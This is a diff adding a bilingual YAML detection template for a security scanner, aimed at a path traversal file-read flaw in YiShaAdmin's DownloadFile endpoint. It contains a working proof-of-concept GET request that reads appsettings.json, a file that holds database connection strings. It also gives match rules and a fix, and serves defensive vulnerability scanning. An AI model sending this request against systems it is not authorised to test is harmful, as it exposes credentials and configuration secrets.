@@ -1,0 +1,55 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-yishaadmin-downloadfile-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/admin/File/DownloadFile?filePath=wwwroot/../appsettings.json&delete=0"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "filePath 相对路径穿越读取应用配置（delete=0 不删除文件）"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      Logging
+      AllowedHosts
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 83
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: []
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "YiShaAdmin DownloadFile 任意文件读取"
+    Description: |
+      YiShaAdmin 管理系统 /admin/File/DownloadFile 接口的 filePath 参数支持相对路径穿越，可读取 wwwroot 之外的任意文件（如 appsettings.json 含数据库连接串）；delete=0 保证不删除源文件。
+      判定依据：.NET 默认 appsettings.json 必含 Logging/AllowedHosts 配置键；下载接口正常仅返回上传文件，出现配置键即证明穿越成功。
+    Solution: |
+      对 filePath 做根目录限定与归一化；下载接口增加权限校验。
+  en:
+    Name: "YiShaAdmin DownloadFile Arbitrary File Read"
+    Description: |
+      The filePath parameter of /admin/File/DownloadFile in YiShaAdmin allows relative traversal beyond wwwroot (e.g. appsettings.json with DB connection strings); delete=0 keeps the source file intact.
+      Detection: default .NET appsettings.json always contains Logging/AllowedHosts keys; the endpoint normally serves uploads only, so config keys prove traversal.
+    Solution: |
+      Pin filePath to the web root with normalization; add auth to the download endpoint.
